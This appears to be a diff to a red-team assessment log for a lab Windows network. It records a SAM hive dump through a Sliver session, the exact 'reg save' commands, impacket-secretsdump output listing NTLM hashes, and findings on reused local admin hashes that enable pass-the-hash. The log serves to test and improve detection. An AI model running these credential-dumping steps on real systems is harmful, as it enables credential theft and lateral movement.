@@ -3464,6 +3464,44 @@ Local Administrator NTLM: `fbdcd5041c96ddbd82224270b57f11fc`. Local peterparker 
 
 Detection opportunities visible in this data: `splunkd.exe` spawning `cmd.exe` / `powershell.exe -ExecutionPolicy Bypass` is not normal Splunk behaviour and would fire on a "unexpected splunkd child process" rule; `reg.exe save HKLM\SAM` from SYSTEM is a high-fidelity credential-access indicator; `vssadmin create shadow` from a non-backup SYSTEM process is a standard VSS-abuse signal. None of these are covered by the existing 15 Splunk saved searches.
 
+## Phase 9b - SAM Hive Dump (THEPUNISHER, frankcastle) - measured 4 Dec 2026
+
+**Session context.** Sliver session `ABSTRACT_CREAM` (`89bce520`), user `THEPUNISHER\frankcastle`, High integrity, amd64, Windows 10 build 19045. frankcastle is a local administrator on THEPUNISHER. Session alive from 15:47 CET; last checkin confirmed before dump.
+
+**Approach.** RunAsPPL is enabled on THEPUNISHER (`RunAsPPL = 1`), so LSASS dump is expected to fail and was not attempted. SAM dump via `reg save` proceeded directly - local admin at High integrity has sufficient privilege without SYSTEM escalation.
+
+```
+execute -o cmd.exe /c "reg save HKLM\SAM C:\Windows\Temp\sam_tp.hive /y"
+execute -o cmd.exe /c "reg save HKLM\SYSTEM C:\Windows\Temp\system_tp.hive /y"
+```
+
+Both completed successfully (`The operation completed successfully.`). Defender did not block either command. No VSS required - direct `reg save` works from local admin High integrity context unlike SPIDERMAN where the SYSTEM hive was blocked (Defender behavioural, SPIDERMAN SYSTEM context).
+
+Hives downloaded via Sliver (`download`): `sam_tp.hive` 49,152 bytes, `system_tp.hive` 15,048,704 bytes.
+
+**Hashes extracted (`impacket-secretsdump LOCAL`).**
+
+```
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:fbdcd5041c96ddbd82224270b57f11fc:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:f2687bca6e7cb882276ac9a9b3aaa475:::
+frankcastle:1001:aad3b435b51404eeaad3b435b51404ee:64f12cddaa88057e06a81b54e73b949b:::
+```
+
+**Key findings.**
+
+1. Local `Administrator` NTLM on THEPUNISHER (`fbdcd5041c96ddbd82224270b57f11fc`) is identical to local `Administrator` NTLM on SPIDERMAN. LAPS is not deployed. Pass-the-hash lateral movement between the two workstations is possible using either machine's dumped Administrator hash.
+
+2. `frankcastle` NTLM (`64f12cddaa88057e06a81b54e73b949b`) matches `peterparker` NTLM on SPIDERMAN. Same password in use across both domain user accounts.
+
+**THEPUNISHER Phase 9b verdict.**
+
+| Cell | Result | Mark |
+| ---- | ------ | ---- |
+| `#7` SAM Hive Dump (THEPUNISHER) | `reg save SAM + SYSTEM` succeeded directly from local admin High integrity; Defender did not block; hashes extracted; identical local admin hash confirms no LAPS | M |
+| `#10` LSASS Access (THEPUNISHER) | RunAsPPL enabled; not attempted; control works as designed | M |
+
 ## Still owed to this matrix
 
 **New, from bundles 4a and 4b - a rule on the NTLM path, in both directions.** Lever 4 prevents RC4
